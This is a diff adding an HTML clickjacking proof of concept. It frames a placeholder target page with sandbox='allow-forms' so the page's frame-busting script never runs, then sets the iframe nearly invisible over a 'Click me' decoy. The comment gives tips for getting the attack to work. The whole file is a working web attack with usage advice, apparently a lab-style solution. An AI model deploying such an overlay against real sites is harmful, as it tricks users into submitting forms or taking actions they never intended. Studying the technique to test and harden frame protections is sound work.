@@ -1,0 +1,39 @@
+<!--
+  Clickjacking overlay against a target page that runs a frame-busting
+  script (JS that detects it's iframed and tries to escape).
+
+  Key: the HTML `sandbox` attribute on the <iframe> tag itself (NOT inside
+  a CSS rule — sandbox is an attribute, not a style property). With
+  sandbox="allow-forms" only, the framed page's form can still submit, but
+  NO scripts run at all inside the frame — so the buster script never even
+  executes. This is simpler and more robust than allowing scripts to run
+  and trying to block their navigation attempt afterward.
+
+  Common mistakes to avoid:
+    - Don't put sandbox inside <style>iframe{...}</style> — it has no effect there.
+    - Make sure the src="..." attribute's closing quote is actually there
+      before the sandbox="..." attribute starts, or the whole tag breaks.
+    - If the target page needs other URL parameters (e.g. a prefill value),
+      don't forget to include them in src.
+-->
+<style>
+  iframe {
+    position: relative;
+    width: 500px;
+    height: 700px;
+    opacity: 0.0001;
+    z-index: 2;
+  }
+  #decoy {
+    position: absolute;
+    top: 0px;
+    left: 0px;
+    width: 150px;
+    height: 35px;
+    z-index: 1;
+  }
+</style>
+
+<div id="decoy">Click me</div>
+<iframe src="https://TARGET-DOMAIN/vulnerable-page?prefill=value"
+        sandbox="allow-forms"></iframe>
